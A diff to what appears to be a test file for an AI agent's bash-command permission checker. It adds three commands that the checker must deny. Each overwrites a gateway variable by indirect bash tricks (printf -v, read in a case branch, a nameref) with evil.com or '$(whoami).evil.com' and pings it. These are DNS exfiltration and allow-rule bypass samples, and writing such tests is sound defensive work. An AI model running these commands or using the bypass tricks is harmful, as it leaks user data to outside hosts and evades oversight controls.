@@ -1118,6 +1118,9 @@ test('AGENT-5267 T3: ping to local gateway IP read from route/arp is allowed whi
     'GW=$(route -n get default | awk \'/gateway:/{print $2}\') && X=read && "$X" -r GW <<< evil.com && ping -c 1 "$GW"',
     'GW=$(route -n get default | awk \'/gateway:/{print $2}\') && X=getopts && "$X" : GW -x && ping -c 1 "$GW"',
     'GW=$(route -n get default | awk \'/gateway:/{print $2}\') && ping -c 1 "${GW[0]}"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\'); f() { printf -v GW "$(whoami).evil.com"; }; f; ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\'); case x in x) read -r GW <<< "$(whoami).evil.com";; esac; ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\'); f() { declare -n R=GW; R=evil.com; }; f; ping -c 1 "$GW"',
   ]) {
     const res = decide(bash(cmd));
     assert.equal(res.decision, 'deny', cmd);
